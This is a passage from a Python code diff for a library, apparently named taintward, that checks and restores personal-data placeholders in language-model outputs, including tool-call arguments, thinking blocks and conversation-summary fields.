+    strings inside one that may be a JSON document (tool call arguments):
+    restore reads those decoded, where "\\nPERSON_1" is a bare PERSON_1."""
+    for s, _ in _strings(value):
+        escaped = "\\" in s
+        if escaped or _TOLERANT_RE.search(s) or _GLUED_RE.search(s):
+            yield s
+        if escaped and level <= _JSON_LEVELS and s.lstrip()[:1] in ("{", "["):
+            for _, part, _ in _json_parts(s):
+                yield from _strings_and_json(part.text, level + 1)
 
 
-def _strings(value: Any, depth: int = 0) -> Iterator[str]:
+def _strings(value: Any, json_content: bool = False, depth: int = 0) -> Iterator[tuple[str, str]]:
+    """Every string in ``value``, and its kind (see ``_diagnose``)."""
     if depth > 64:
         return
     if isinstance(value, str):
-        if "\\u003c" in value and value.lstrip()[:1] in ("{", "["):
-            try:  # JSON tool arguments with an escaped "<" (Ollama)
-                yield from _strings(json.loads(value), depth + 1)
-                return
-            except ValueError:
-                pass
-        yield value
+        yield value, "text"
     elif isinstance(value, Mapping):
-        for v in value.values():
-            yield from _strings(v, depth + 1)
+        kind = value.get("type")
+        for k, v in value.items():
+            if isinstance(k, str):
+                yield k, "key"
+            if _is_thinking(kind, k, v):
+                yield v, "thinking"
+            elif _is_json_field(k, v, json_content):
+                yield v, "json"
+            else:
+                yield from _strings(v, json_content, depth + 1)
     elif isinstance(value, (list, tuple)):
         for v in value:
-            yield from _strings(v, depth + 1)
+            yield from _strings(v, json_content, depth + 1)
+
+
+def _is_thinking(kind: Any, name: Any, value: Any) -> bool:
+    """Is the field ``name`` a text that the provider signs: of a thinking
+    block, or of a summary of the conversation (``compaction``)? ``kind``: the
+    block's type (``reasoning``: LangChain's v1 format)."""
+    return isinstance(value, str) and (
+        kind == name and name in ("thinking", "reasoning") or kind == "compaction" and name == "content")
+
+
+def _is_json_field(name: Any, value: Any, json_content: bool = False) -> bool:
+    """Is this field of a model's answer JSON for a program (``restore_json``)?"""
+    return isinstance(value, str) and (name == "arguments" or json_content and name in ("content", "text"))
 
 
 def check_output(pmap: PlaceholderMap, raw_output: Any, *, span: Any = None,
-                 strict: bool = False, spaced: bool = True) -> dict[str, list[str]]:
+                 strict: bool = False, spaced: bool = True,
+                 json_content: bool = False) -> dict[str, list[str]]:
     """Check a model answer (the placeholder version, before restore).
 
     Records ``taintward.placeholders.repaired`` / ``.lost`` / ``.unknown`` /
@@ -1055,10 +1819,11 @@ def check_output(pmap: PlaceholderMap, raw_output: Any, *, span: Any = None,
     warning when something could not be restored, and raises
     ``PlaceholderRestoreError`` in strict mode. Blocked placeholders (inside
     a link address, gap G1) are logged but never raise. ``spaced=False`` for
-    a streamed answer (see ``PlaceholderMap.diagnose``)."""
+    a streamed answer (see ``PlaceholderMap.diagnose``). ``json_content``:
+    as in ``PlaceholderMap.restore_inplace``."""
     found: dict[str, list[str]] = {"repaired": [], "lost": [], "unknown": [], "blocked": []}
-    for s in _strings(raw_output):
-        for k, v in pmap.diagnose(s, spaced=spaced).items():
+    for s, kind in _strings(raw_output, json_content):
+        for k, v in pmap._diagnose(s, spaced, kind).items():
             found[k].extend(v)
     if span is not None:
         for k, v in found.items():
